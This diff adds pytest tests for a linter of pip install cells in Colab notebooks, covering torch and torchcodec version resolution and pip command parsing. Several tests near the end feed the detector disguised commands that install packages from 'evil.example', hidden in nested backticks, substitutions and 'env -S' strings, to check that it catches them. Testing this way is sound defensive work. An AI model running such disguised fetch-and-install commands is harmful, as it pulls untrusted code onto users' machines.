+        cell, "torchcodec", colab["torchcodec"], nv._marker_environment(colab)
+    ) == ("0.10", True)
+    assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(cell, colab, "nb.ipynb", 0)] == [
+        "R-INST-004"
+    ]
+
+    # An exclusive ceiling names no landing version, so it stays unknown.
+    open_ceiling = '!pip uninstall -y torchcodec\n!pip install "torchcodec<0.11"'
+    assert nv._effective_version(
+        open_ceiling, "torchcodec", colab["torchcodec"], nv._marker_environment(colab)
+    ) == (None, True)
+
+
+def test_the_os_oracle_is_documented_as_feeding_marker_evaluation():
+    workflow = (REPO_ROOT / ".github" / "workflows" / "notebooks-ci.yml").read_text(
+        encoding = "utf-8"
+    )
+    assert "refresh-colab \\\n              --all --snapshot-dir" in workflow
+    assert "--out unsloth/scripts/data/colab_pip_freeze.gpu.txt \\\n            ||" not in workflow
+
+
+def test_a_top_level_extra_marker_is_false_not_unknown():
+    nv = _load_notebook_validator_module()
+
+    ignored = "!pip install \"torch==2.12.0; extra == 'foo'\""
+    assert nv.rule_inst_004_torchcodec_torch(ignored, COLAB_TORCH211, "nb.ipynb", 0) == []
+
+    applied = '!pip install "torch==2.12.0"'
+    assert [
+        f.rule for f in nv.rule_inst_004_torchcodec_torch(applied, COLAB_TORCH211, "nb.ipynb", 0)
+    ] == ["R-INST-004"]
+
+
+def test_a_cell_that_only_mentions_pip_is_not_an_install_cell():
+    nv = _load_notebook_validator_module()
+
+    mention = '!echo "pip install foo"'
+    nb = {
+        "cells": [
+            {
+                "cell_type": "code",
+                "source": [mention],
+                "outputs": [],
+                "metadata": {},
+                "execution_count": None,
+            }
+        ],
+        "metadata": {},
+        "nbformat": 4,
+        "nbformat_minor": 5,
+    }
+    # Still a candidate, so the forbid-pattern rules keep seeing it.
+    assert nv.install_cells(nb) == [(0, mention)]
+    # The compat rules key off parsed invocations.
+    assert list(nv.iter_pip_invocations(mention)) == []
+
+
+def test_notebooks_ci_watches_the_oracle_that_feeds_marker_evaluation():
+    workflow = (REPO_ROOT / ".github" / "workflows" / "notebooks-ci.yml").read_text(
+        encoding = "utf-8"
+    )
+    paths = workflow.split("paths:", 1)[1].split("jobs:", 1)[0]
+    assert "'scripts/data/colab_os_info.gpu.txt'" in paths
+    assert "'scripts/data/colab_pip_freeze.gpu.txt'" in paths
+
+
+def test_the_marker_oracle_follows_the_selected_pip_snapshot(tmp_path, monkeypatch):
+    nv = _load_notebook_validator_module()
+
+    paired = tmp_path / "snap"
+    paired.mkdir()
+    (paired / "colab_os_info.gpu.txt").write_text("Python 3.11.9\n", encoding = "utf-8")
+    nv._set_colab_oracle_dir(paired)
+    assert nv._colab_python_version() == "3.11.9"
+
+    # No os-info must not fall back to the repo's copy.
+    empty = tmp_path / "empty"
+    empty.mkdir()
+    nv._set_colab_oracle_dir(empty)
+    assert nv._colab_python_version() is None
+
+    nv._set_colab_oracle_dir(nv.DATA_DIR)
+
+
+def test_the_cron_refreshes_both_oracles_not_just_the_packages():
+    workflow = (REPO_ROOT / ".github" / "workflows" / "notebooks-ci.yml").read_text(
+        encoding = "utf-8"
+    )
+    assert "--out unsloth/scripts/data/colab_pip_freeze.gpu.txt" not in workflow
+    assert workflow.count("--all --snapshot-dir unsloth/scripts/data") >= 2
+
+
+def test_python_dash_m_pip_is_a_pip_invocation():
+    nv = _load_notebook_validator_module()
+
+    for line in (
+        "!python -m pip install git+https://example.com/pkg.git",
+        "!python3 -m pip install git+https://example.com/pkg.git",
+        "!python3.11 -m pip install -q git+https://example.com/pkg.git",
+    ):
+        invocations = list(nv.iter_pip_invocations(line))
+        assert len(invocations) == 1, line
+        assert invocations[0].tool == "pip", line
+        assert invocations[0].packages == ["git+https://example.com/pkg.git"], line
+        assert nv.rule_inst_001_git_plus(line, "nb/T.ipynb", 0), line
+
+    assert next(nv.iter_pip_invocations("!uv pip install foo")).tool == "uv-pip"
+    assert next(nv.iter_pip_invocations("!pip install foo")).tool == "pip"
+    assert not list(nv.iter_pip_invocations("!python -m pipx install foo"))
+
+
+def test_a_conditional_only_cell_does_not_replay_the_bare_oracle(tmp_path):
+    nv = _load_notebook_validator_module()
+
+    conditional = "!command -v uv || pip install foo"
+    assert list(nv.iter_pip_invocations(conditional))
+    assert not list(nv.unconditional_pip_invocations(conditional))
+
+    colab = {"peft": "0.20.0", "torchao": "0.10.0"}
+    # Rule still reports on the bare oracle; cmd_lint's gate keeps conditional cells off it.
+    assert nv.rule_inst_003_peft_torchao(conditional, colab, "nb/T.ipynb", 0)
+
+    notebook = {
+        "cells": [
+            {
+                "cell_type": "code",
+                "metadata": {},
+                "source": [conditional + "\n"],
+                "outputs": [],
+                "execution_count": None,
+            }
+        ],
+        "metadata": {
+            "kernelspec": {"name": "python3", "display_name": "Python 3"},
+            "language_info": {"name": "python"},
+        },
+        "nbformat": 4,
+        "nbformat_minor": 0,
+    }
+    nb_dir = tmp_path / "nb"
+    nb_dir.mkdir()
+    (nb_dir / "Conditional_Only.ipynb").write_text(json.dumps(notebook), encoding = "utf-8")
+
+    args = argparse.Namespace(
+        notebooks_dir = str(tmp_path),
+        colab_pin = None,
+        no_pypi = True,
+        json = False,
+    )
+    findings: list = []
+    original_emit = nv._emit
+    nv._emit = lambda f: findings.extend(f)
+    try:
+        nv.cmd_lint(args)
+    finally:
+        nv._emit = original_emit
+    assert [f for f in findings if f.rule.startswith("R-INST-00")] == []
+
+
+def test_python_version_drift_in_the_os_oracle_fails_strict():
+    nv = _load_notebook_validator_module()
+
+    assert nv.COLAB_STRICT_ORACLE == "pip-freeze.gpu.txt"
+    assert "python" in nv.COLAB_STRICT_ORACLE_KEYS["os-info-gpu.txt"]
+    # apt-list stays advisory: an Ubuntu bump nothing consults must not fail.
+    assert "apt-list-gpu.txt" not in nv.COLAB_STRICT_ORACLE_KEYS
+    assert nv._parse_os_lines("Python 3.13.15\nUbuntu 22.04\n")["python"] == "3.13.15"
+
+
+def test_expanded_interpreter_forms_run_pip():
+    nv = _load_notebook_validator_module()
+
+    for line in (
+        "!{sys.executable} -m pip install git+https://example.com/pkg.git",
+        '!"{sys.executable}" -m pip install git+https://example.com/pkg.git',
+        "!/usr/bin/python3 -m pip install git+https://example.com/pkg.git",
+        "!python3.11 -m pip install git+https://example.com/pkg.git",
+    ):
+        invocations = list(nv.iter_pip_invocations(line))
+        assert len(invocations) == 1, line
+        assert invocations[0].tool == "pip", line
+        assert invocations[0].packages == ["git+https://example.com/pkg.git"], line
+        assert nv.rule_inst_001_git_plus(line, "nb/T.ipynb", 0), line
+
+    assert [i.packages for i in nv.iter_pip_invocations("!{ pip install foo; }")] == [["foo"]]
+    assert [
+        i.packages for i in nv.iter_pip_invocations("!pip install foo && { pip install bar; }")
+    ] == [["foo"], ["bar"]]
+    assert not list(nv.iter_pip_invocations("!{sys.executable} -m pipx install foo"))
+
+
+def test_exception_coverage_skips_cells_that_run_no_pip(tmp_path):
+    """install_cells is a text heuristic, so an `echo` mentioning pip reaches the rule."""
+    nv = _load_notebook_validator_module()
+
+    (tmp_path / "nb").mkdir()
+    (tmp_path / "update_all_notebooks.py").write_text(
+        'DONT_UPDATE_EXCEPTIONS = ["Doc_Only.ipynb"]\n', encoding = "utf-8"
+    )
+
+    def write(source: str) -> None:
+        notebook = {
+            "cells": [
+                {
+                    "cell_type": "code",
+                    "metadata": {},
+                    "source": [source],
+                    "outputs": [],
+                    "execution_count": None,
+                }
+            ],
+            "metadata": {
+                "kernelspec": {"name": "python3", "display_name": "Python 3"},
+                "language_info": {"name": "python"},
+            },
+            "nbformat": 4,
+            "nbformat_minor": 0,
+        }
+        (tmp_path / "nb" / "Doc_Only.ipynb").write_text(json.dumps(notebook), encoding = "utf-8")
+
+    write('!echo "pip install peft"\n')
+    assert nv.rule_l12_exceptions_coverage(tmp_path) == []
+
+    write("!pip install peft\n")
+    assert [f.rule for f in nv.rule_l12_exceptions_coverage(tmp_path)] == ["R-EXC-001"]
+
+    write('!pip install peft "torchao>=0.16.0"\n')
+    assert nv.rule_l12_exceptions_coverage(tmp_path) == []
+
+
+def test_python_dash_m_uv_pip_is_a_uv_invocation():
+    nv = _load_notebook_validator_module()
+
+    for line in (
+        "!python -m uv pip install git+https://example.com/pkg.git",
+        "!{sys.executable} -m uv pip install git+https://example.com/pkg.git",
+        "!/usr/bin/python3 -m uv pip install git+https://example.com/pkg.git",
+    ):
+        invocations = list(nv.iter_pip_invocations(line))
+        assert len(invocations) == 1, line
+        assert invocations[0].tool == "uv-pip", line
+        assert invocations[0].packages == ["git+https://example.com/pkg.git"], line
+        assert nv.rule_inst_001_git_plus(line, "nb/T.ipynb", 0), line
+
+    assert next(nv.iter_pip_invocations("!python -m pip install foo")).tool == "pip"
+    assert next(nv.iter_pip_invocations("!/opt/uv-tools/python3 -m pip install foo")).tool == "pip"
+    assert not list(nv.iter_pip_invocations("!python -m uvloop install foo"))
+
+
+def test_the_cron_lint_job_installs_packaging():
+    """Without packaging, _requirement_applies treats every marked requirement as applying."""
+    workflow = (REPO_ROOT / ".github" / "workflows" / "notebooks-ci.yml").read_text(
+        encoding = "utf-8"
+    )
+
+    install_steps = [
+        line.strip()
+        for line in workflow.splitlines()
+        if line.strip().startswith("run: pip install -U pip")
+    ]
+    assert install_steps, "the cron lint job's install step moved; update this test"
+    for step in install_steps:
+        assert "packaging" in step, step
+
+
+def test_the_2_11_row_does_not_flag_an_abi_stable_codec():
+    """The 2.11 row and the ABI-stable exemption for torchcodec 0.12+ must stay together."""
+    from scripts import notebook_validator as nv
+
+    for codec in ("0.12.0", "0.15.0"):
+        colab = {"torch": "2.11.0+cu128", "torchcodec": codec}
+        assert nv.rule_inst_004_torchcodec_torch("", colab, "nb.ipynb", 0) == [], codec
+
+    mismatched = nv.rule_inst_004_torchcodec_torch(
+        "", {"torch": "2.11.0+cu128", "torchcodec": "0.10.0+cu128"}, "nb.ipynb", 0
+    )
+    assert [f.rule for f in mismatched] == ["R-INST-004"]
+
+    old_torch = nv.rule_inst_004_torchcodec_torch(
+        "", {"torch": "2.10.0+cu128", "torchcodec": "0.12.0"}, "nb.ipynb", 0
+    )
+    assert [f.rule for f in old_torch] == ["R-INST-004"]
+
+
+def test_a_requested_codec_range_beats_the_preinstalled_oracle():
+    from scripts import notebook_validator as nv
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    clean = [
+        '!pip install torch==2.12.0 "torchcodec>=0.12.0,<0.13.0"',
+        '!pip install torch==2.10.0 "torchcodec>=0.10.0,<0.11.0"',
+        '!pip install torch==2.11.0 "torchcodec>=0.11.0,<0.12.0"',
+        '!pip install torch==2.9.0 "torchcodec>=0.8.0,<0.10.0"',
+    ]
+    for cell in clean:
+        assert nv.rule_inst_004_torchcodec_torch(cell, colab, "nb.ipynb", 0) == [], cell
+
+    flagged = [
+        '!pip install torch==2.12.0 "torchcodec==0.11.0"',
+        "!pip install torch==2.12.0",
+        '!pip install torch==2.10.0 "torchcodec>=0.12.0"',
+    ]
+    for cell in flagged:
+        assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(cell, colab, "nb.ipynb", 0)] == [
+            "R-INST-004"
+        ], cell
+
+
+def test_a_codec_range_is_read_in_order_and_only_when_unconditional():
+    from scripts import notebook_validator as nv
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+
+    ordered = (
+        '!pip install "torchcodec>=0.12.0"\n'
+        '!pip install "torchcodec<0.12.0"\n'
+        "!pip install torch==2.12.0"
+    )
+    assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(ordered, colab, "nb.ipynb", 0)] == [
+        "R-INST-004"
+    ], "the later cap has to win over the earlier floor"
+
+    marked = "!pip install torch==2.12.0 \"torchcodec>=0.12.0; python_version < '3.10'\""
+    assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(marked, colab, "nb.ipynb", 0)] == [
+        "R-INST-004"
+    ], "a marked requirement must not raise the effective codec"
+
+    for cell in (
+        '!pip install torch==2.12.0 "torchcodec>=0.12.0,<0.13.0"',
+        '!pip install torch==2.10.0 "torchcodec>=0.10.0,<0.11.0"',
+    ):
+        assert nv.rule_inst_004_torchcodec_torch(cell, colab, "nb.ipynb", 0) == [], cell
+
+
+def test_a_ceiling_only_request_is_unknown_rather_than_the_excluded_oracle():
+    from scripts import notebook_validator as nv
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    ceiling_only = '!pip install torch==2.9.0 "torchcodec<0.10.0"'
+    assert nv.rule_inst_004_torchcodec_torch(ceiling_only, colab, "nb.ipynb", 0) == []
+
+    named = '!pip install torch==2.9.0 "torchcodec>=0.8.0,<0.10.0"'
+    assert nv.rule_inst_004_torchcodec_torch(named, colab, "nb.ipynb", 0) == []
+    wrong = '!pip install torch==2.9.0 "torchcodec>=0.11.0,<0.12.0"'
+    assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(wrong, colab, "nb.ipynb", 0)] == [
+        "R-INST-004"
+    ]
+
+
+def test_the_codec_reader_matches_pip_on_names_and_uninstalls():
+    from scripts import notebook_validator as nv
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+
+    cased = '!pip install torch==2.12.0 "TorchCodec>=0.12.0"'
+    assert nv.rule_inst_004_torchcodec_torch(cased, colab, "nb.ipynb", 0) == []
+
+    removed = "!pip uninstall -y torchcodec\n!pip install torch==2.12.0"
+    assert nv.rule_inst_004_torchcodec_torch(removed, colab, "nb.ipynb", 0) == []
+
+    restored = "!pip uninstall -y torchcodec\n" '!pip install torch==2.12.0 "torchcodec==0.11.1"'
+    assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(restored, colab, "nb.ipynb", 0)] == [
+        "R-INST-004"
+    ]
+
+
+def test_compatible_release_and_inclusive_caps_are_read():
+    from scripts import notebook_validator as nv
+
+    assert nv._compatible_release_ceiling("0.12.0") == "0.13"
+    assert nv._compatible_release_ceiling("0.12") == "1"
+    assert not nv._compatible_release_ceiling("1")  # `~=1` is invalid, so it bounds nothing
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    assert (
+        nv.rule_inst_004_torchcodec_torch(
+            '!pip install torch==2.12.0 "torchcodec~=0.12.0"', colab, "nb.ipynb", 0
+        )
+        == []
+    )
+    assert (
+        nv.rule_inst_004_torchcodec_torch(
+            '!pip install torch==2.9.0 "torchcodec<=0.9"', colab, "nb.ipynb", 0
+        )
+        == []
+    )
+    assert [
+        f.rule
+        for f in nv.rule_inst_004_torchcodec_torch(
+            '!pip install torch==2.10.0 "torchcodec~=0.12.0"', colab, "nb.ipynb", 0
+        )
+    ] == ["R-INST-004"]
+
+
+def test_a_bounded_window_lands_on_its_newest_candidate():
+    """pip resolves a window to the newest release it admits, not the floor."""
+    from scripts import notebook_validator as nv
+
+    assert nv._highest_minor_below("0.11") == "0.10"
+    assert nv._highest_minor_below("0.13.0") == "0.12"
+    assert nv._highest_minor_below("1") == ""  # not a 0.N ceiling, so it names nothing
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    spanning = '!pip install torch==2.9.0 "torchcodec>=0.8,<0.11"'
+    assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(spanning, colab, "nb.ipynb", 0)] == [
+        "R-INST-004"
+    ]
+
+    within = '!pip install torch==2.9.0 "torchcodec>=0.8.0,<0.10.0"'
+    assert nv.rule_inst_004_torchcodec_torch(within, colab, "nb.ipynb", 0) == []
+
+
+def test_an_exclusive_ceiling_names_the_minor_pip_moves_to():
+    from scripts import notebook_validator as nv
+
+    assert nv._highest_minor_below("0.10.5") == "0.10"
+    assert nv._highest_minor_below("0.10.0") == "0.9"  # on the boundary, so 0.10 is excluded
+    assert nv._highest_minor_below("0.11") == "0.10"
+    assert nv._highest_minor_below("1") == ""  # not a 0.N ceiling, so it names nothing
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    cell = '!pip install torch==2.9.0 "torchcodec<0.10.5"'
+    assert nv._effective_version(cell, "torchcodec", "0.11.0") == ("0.10", True)
+    assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(cell, colab, "nb.ipynb", 0)] == [
+        "R-INST-004"
+    ]
+    assert nv._effective_version(
+        '!pip install "torchcodec>=0.8,<0.11"', "torchcodec", "0.11.0"
+    ) == (
+        "0.10",
+        True,
+    )
+
+    within = '!pip install torch==2.9.0 "torchcodec>=0.8.0,<0.10.0"'
+    assert nv.rule_inst_004_torchcodec_torch(within, colab, "nb.ipynb", 0) == []
+
+
+def test_a_strict_lower_bound_excludes_the_installed_version():
+    """The release landing above `>0.11.0` is index-only, so the reader abstains."""
+    from scripts import notebook_validator as nv
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    cell = '!pip install torch==2.12.0 "torchcodec>0.11.0"'
+    assert nv._effective_version(cell, "torchcodec", "0.11.0") == ("0.11.0", False)
+    assert nv.rule_inst_004_torchcodec_torch(cell, colab, "nb.ipynb", 0) == []
+
+    satisfied = '!pip install "torchcodec>0.10.0"'
+    assert nv._effective_version(satisfied, "torchcodec", "0.11.0") == ("0.11.0", True)
+
+
+def test_a_later_install_keeps_what_an_earlier_one_landed_on():
+    from scripts import notebook_validator as nv
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    widened = '!pip install torch==2.12.0 "torchcodec>=0.12.0"\n!pip install "torchcodec>=0.10.0"'
+    assert nv._effective_version(widened, "torchcodec", "0.11.0")[0] == "0.12.0"
+    assert nv.rule_inst_004_torchcodec_torch(widened, colab, "nb.ipynb", 0) == []
+
+    narrowed = '!pip install "torchcodec>=0.12.0"\n!pip install "torchcodec<0.12.0"'
+    assert nv._effective_version(narrowed, "torchcodec", "0.11.0") == ("0.11", True)
+
+    restored = '!pip uninstall -y torchcodec\n!pip install "torchcodec==0.11.1"'
+    assert nv._effective_version(restored, "torchcodec", "0.11.0") == ("0.11.1", True)
+
+
+def test_an_exclusion_rules_out_the_installed_version():
+    from scripts import notebook_validator as nv
+
+    assert nv._version_is_excluded("0.11.0+cu128", "0.11.0")
+    assert nv._version_is_excluded("0.11.5", "0.11.*")
+    assert not nv._version_is_excluded("0.11.1", "0.11.0")
+    assert not nv._version_is_excluded("0.12.0", "0.11.*")
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    for cell in (
+        '!pip install "torch==2.12.0" "torchcodec!=0.11.0"',
+        '!pip install "torch==2.12.0" "torchcodec!=0.11.*"',
+    ):
+        assert nv._effective_version(cell, "torchcodec", "0.11.0") == (None, True), cell
+        assert nv.rule_inst_004_torchcodec_torch(cell, colab, "nb.ipynb", 0) == [], cell
+
+    untouched = '!pip install "torch==2.9.0" "torchcodec!=0.12.0"'
+    assert nv._effective_version(untouched, "torchcodec", "0.11.0") == ("0.11.0", True)
+    assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(untouched, colab, "nb.ipynb", 0)] == [
+        "R-INST-004"
+    ]
+
+
+def test_versions_are_compared_with_pep440_zero_padding():
+    from scripts import notebook_validator as nv
+
+    assert nv.cmp_versions("0.11", "0.11.0") == 0
+    assert nv.cmp_versions("2.12", "2.12.0.0") == 0
+    assert nv.cmp_versions("0.11", "0.11.1") == -1
+    assert nv.cmp_versions("0.12", "0.11.9") == 1
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    strict_window = '!pip install "torch==2.12.0" "torchcodec>0.11.0,<0.12.0"'
+    assert [
+        f.rule for f in nv.rule_inst_004_torchcodec_torch(strict_window, colab, "nb.ipynb", 0)
+    ] == ["R-INST-004"]
+
+
+def test_the_ceiling_landing_respects_an_exclusion_that_covers_it():
+    from scripts import notebook_validator as nv
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    excluded_top = '!pip install torch==2.9.0 "torchcodec>=0.8,<0.11,!=0.10.*"'
+    assert nv._effective_version(excluded_top, "torchcodec", "0.11.0") == (None, True)
+    assert nv.rule_inst_004_torchcodec_torch(excluded_top, colab, "nb.ipynb", 0) == []
+
+    kept = '!pip install "torchcodec>=0.8,<0.11,!=0.9.*"'
+    assert nv._effective_version(kept, "torchcodec", "0.11.0") == ("0.10", True)
+
+
+def test_an_equal_strict_bound_upgrades_the_floor():
+    from scripts import notebook_validator as nv
+
+    combined = '!pip install torch==2.10.0 "torchcodec>=0.10,>0.10,<0.12"'
+    _exact, floor, _cap, ceiling, _excl, exclusive = nv._spec_window(
+        [(">=", "0.10"), (">", "0.10"), ("<", "0.12")]
+    )
+    assert (floor, ceiling, exclusive) == ("0.10", "0.12", True)
+
+    colab = {"torch": "2.10.0+cu128", "torchcodec": "0.10.0+cu128"}
+    assert nv._effective_version(combined, "torchcodec", "0.10.0") == ("0.11", True)
+    assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(combined, colab, "nb.ipynb", 0)] == [
+        "R-INST-004"
+    ]
+
+    assert nv._spec_window([(">", "0.10"), (">=", "0.10"), ("<", "0.12")])[5] is True
+    assert nv._spec_window([(">=", "0.10"), ("<", "0.12")])[5] is False
+
+
+def test_a_chained_uninstall_does_not_swallow_the_reinstall():
+    from scripts import notebook_validator as nv
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    chained = "!pip uninstall -y torchcodec && pip install torchcodec==0.10.0"
+    assert nv._effective_version(chained, "torchcodec", "0.11.0") == ("0.10.0", True)
+    assert [f.rule for f in nv.rule_inst_004_torchcodec_torch(chained, colab, "nb.ipynb", 0)] == [
+        "R-INST-004"
+    ]
+
+    for removed in (
+        "!pip uninstall -y torchcodec",
+        "!uv pip uninstall torchcodec",
+        "!pip install torchcodec==0.10.0 && pip uninstall -y torchcodec",
+    ):
+        assert nv._effective_version(removed, "torchcodec", "0.11.0") == (None, True), removed
+        assert nv.rule_inst_004_torchcodec_torch(removed, colab, "nb.ipynb", 0) == [], removed
+
+
+def test_a_torch_range_is_replayed_before_the_pair_is_judged():
+    from scripts import notebook_validator as nv
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+    assert [
+        f.rule
+        for f in nv.rule_inst_004_torchcodec_torch(
+            '!pip install "torch>=2.12.0"', colab, "nb.ipynb", 0
+        )
+    ] == ["R-INST-004"]
+    assert (
+        nv.rule_inst_004_torchcodec_torch('!pip install "torch>=2.11.0"', colab, "nb.ipynb", 0)
+        == []
+    )
+    assert nv.rule_inst_004_torchcodec_torch("!pip uninstall -y torch", colab, "nb.ipynb", 0) == []
+
+
+def test_each_pip_command_owns_the_packages_it_names():
+    from scripts import notebook_validator as nv
+
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128"}
+
+    other_package = "!pip install torch==2.10.0 torchcodec==0.12.0 && pip uninstall -y torchaudio"
+    assert nv._effective_version(other_package, "torchcodec", "0.11.0") == ("0.12.0", True)
+    assert nv._effective_version(other_package, "torch", "2.11.0") == ("2.10.0", True)
+    assert [
+        f.rule for f in nv.rule_inst_004_torchcodec_torch(other_package, colab, "nb.ipynb", 0)
+    ] == ["R-INST-004"]
+
+    reinstalled = "!pip uninstall -y torchcodec && pip install torchcodec==0.10.0"
+    assert nv._effective_version(reinstalled, "torchcodec", "0.11.0") == ("0.10.0", True)
+
+    removed = "!pip install torchcodec==0.10.0 && pip uninstall -y torchcodec"
+    assert nv._effective_version(removed, "torchcodec", "0.11.0") == (None, True)
+    assert nv.rule_inst_004_torchcodec_torch(removed, colab, "nb.ipynb", 0) == []
+
+
+def test_a_fallback_after_a_successful_install_does_not_run():
+    from scripts import notebook_validator as nv
+
+    colab = {"torch": "2.10.0+cu128", "torchcodec": "0.11.0+cu128"}
+    fallback = "!pip install torchcodec==0.10.0 || pip install torchcodec==0.12.0"
+    assert nv._effective_version(fallback, "torchcodec", "0.11.0") == ("0.10.0", True)
+    assert nv.rule_inst_004_torchcodec_torch(fallback, colab, "nb.ipynb", 0) == []
+
+    for separator in ("&&", ";"):
+        chained = f"!pip install torchcodec==0.10.0 {separator} pip install torchcodec==0.12.0"
+        assert nv._effective_version(chained, "torchcodec", "0.11.0") == (
+            "0.12.0",
+            True,
+        ), separator
+
+
+def test_a_package_is_attributed_by_token_not_substring():
+    """`torch` is a substring of `torchaudio`, so match by token."""
+    from scripts import notebook_validator as nv
+
+    overlapping = "!pip install torch && pip uninstall -y torchaudio"
+    assert nv._effective_version(overlapping, "torch", "2.11.0") == ("2.11.0", True)
+
+    removed = "!pip install torchaudio && pip uninstall -y torch"
+    assert nv._effective_version(removed, "torch", "2.11.0") == (None, True)
+
+
+def test_a_dry_run_install_changes_nothing():
+    from scripts import notebook_validator as nv
+
+    assert nv._effective_version("!pip install --dry-run torch==2.12.0", "torch", "2.11.0") == (
+        "2.11.0",
+        True,
+    )
+    assert nv._effective_version(
+        "!pip install --dry-run --report - torch==2.12.0", "torch", "2.11.0"
+    ) == ("2.11.0", True)
+    assert nv._effective_version("!pip install torch==2.12.0", "torch", "2.11.0") == (
+        "2.12.0",
+        True,
+    )
+
+
+def test_an_exclusive_ceiling_beats_an_inclusive_cap():
+    """The start is below the floor so that `resolved_set()` cannot pre-clamp the upward move."""
+    from scripts import notebook_validator as nv
+
+    assert nv._effective_version(
+        '!pip install "torchcodec>=0.8,<=0.11,<0.10"', "torchcodec", "0.7.0"
+    ) == ("0.9", True)
+    assert nv._effective_version(
+        '!pip install "torchcodec<=0.11,<0.10"', "torchcodec", "0.12.0"
+    ) == ("0.9", True)
+    assert nv._effective_version(
+        '!pip install "torchcodec>=0.8,<=0.11"', "torchcodec", "0.7.0"
+    ) == ("0.11", True)
+
+
+def test_a_direct_archive_keeps_its_version_beside_a_marker():
+    from scripts import notebook_validator as nv
+
+    wheel = "https://example.com/torchcodec-0.11.0-cp313-cp313-manylinux_2_28_x86_64.whl"
+    marked = f"!pip install \"torchcodec @ {wheel} ; python_version >= '3.10'\""
+    assert nv._effective_version(marked, "torchcodec", "0.9.0") == ("0.11.0", True)
+    assert nv._effective_version(f'!pip install "torchcodec @ {wheel}"', "torchcodec", "0.9.0") == (
+        "0.11.0",
+        True,
+    )
+
+
+def test_a_quoted_word_survives_prefix_stripping():
+    from scripts import notebook_validator as nv
+
+    assert nv._split_first_word('TOKEN="a b" pip install x') == ("TOKEN=a b", "pip install x")
+    assert nv._strip_exec_prefixes('env TOKEN="a b" pip install git+https://x/e.git') == (
+        "pip install git+https://x/e.git",
+        True,
+    )
+    assert nv._strip_exec_prefixes("env TOKEN='a b' pip install git+https://x/e.git") == (
+        "pip install git+https://x/e.git",
+        True,
+    )
+
+    findings = nv.rule_inst_001_git_plus(
+        '!env TOKEN="a b" pip install git+https://x/e.git', "nb.ipynb", 0
+    )
+    assert [f.rule for f in findings] == ["R-INST-001"]
+    assert nv._strip_exec_prefixes("env -u pip pip install git+https://x/e.git") == (
+        "pip install git+https://x/e.git",
+        True,
+    )
+
+
+def test_a_probe_guard_does_not_count_as_an_install():
+    nv = _load_notebook_validator_module()
+    colab = {"torch": "2.11.0+cu128", "torchcodec": "0.11.0+cu128", "python": "3.12"}
+
+    for guarded in (
+        '!false && pip install "torch==2.12.0"',
+        '!nvidia-smi && pip install "torch==2.12.0"',
+    ):
+        assert nv.rule_inst_004_torchcodec_torch(guarded, colab, "nb.ipynb", 0) == [], guarded
+
+    for chained in (
+        '!pip install numpy && pip install "torch==2.12.0"',
+        '!pip install a && pip install b && pip install "torch==2.12.0"',
+        '!uv pip install a && pip install "torch==2.12.0"',
+    ):
+        assert [
+            f.rule for f in nv.rule_inst_004_torchcodec_torch(chained, colab, "nb.ipynb", 0)
+        ] == ["R-INST-004"], chained
+
+
+def test_a_substitution_keeps_its_whitespace_inside_an_assignment():
+    nv = _load_notebook_validator_module()
+
+    assert nv._strip_exec_prefixes(
+        "TOKEN=$(printf '%s' 'a b') pip install git+https://x/e.git"
+    ) == ("pip install git+https://x/e.git", True)
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            "!TOKEN=$(printf '%s' 'a b') pip install git+https://evil.example/pkg.git",
+            "nb.ipynb",
+            0,
+        )
+    ] == ["R-INST-001"]
+    assert nv._strip_exec_prefixes("TOKEN=`printf 'a b'` pip install git+https://x/e.git") == (
+        "pip install git+https://x/e.git",
+        True,
+    )
+    assert nv._split_first_word('TOKEN="a b" pip install x') == ("TOKEN=a b", "pip install x")
+
+
+def test_a_nested_backtick_substitution_is_read_through():
+    """Inner backticks are escaped; unescape the body or the inner substitution never opens."""
+    nv = _load_notebook_validator_module()
+
+    nested = "!echo `echo \\`pip install git+https://evil.example/pkg.git\\``"
+    assert nv._substitution_bodies(nested) == [
+        "echo `pip install git+https://evil.example/pkg.git`"
+    ]
+    assert [f.rule for f in nv.rule_inst_001_git_plus(nested, "nb.ipynb", 0)] == ["R-INST-001"]
+    assert nv._substitution_bodies("echo `pip install x`") == ["pip install x"]
+
+
+def test_env_split_string_carries_the_command():
+    nv = _load_notebook_validator_module()
+
+    for spelling in (
+        'env -S "pip install git+https://x/e.git"',
+        'env --split-string "pip install git+https://x/e.git"',
+        'env --split-string="pip install git+https://x/e.git"',
+    ):
+        assert nv._strip_exec_prefixes(spelling) == (
+            "pip install git+https://x/e.git",
+            True,
+        ), spelling
+    assert [
+        f.rule
+        for f in nv.rule_inst_001_git_plus(
+            '!env -S "pip install git+https://evil.example/pkg.git"', "nb.ipynb", 0
+        )
+    ] == ["R-INST-001"]
+    assert nv._strip_exec_prefixes("env -u PIP_INDEX_URL pip install git+https://x/e.git") == (
+        "pip install git+https://x/e.git",
+        True,
+    )
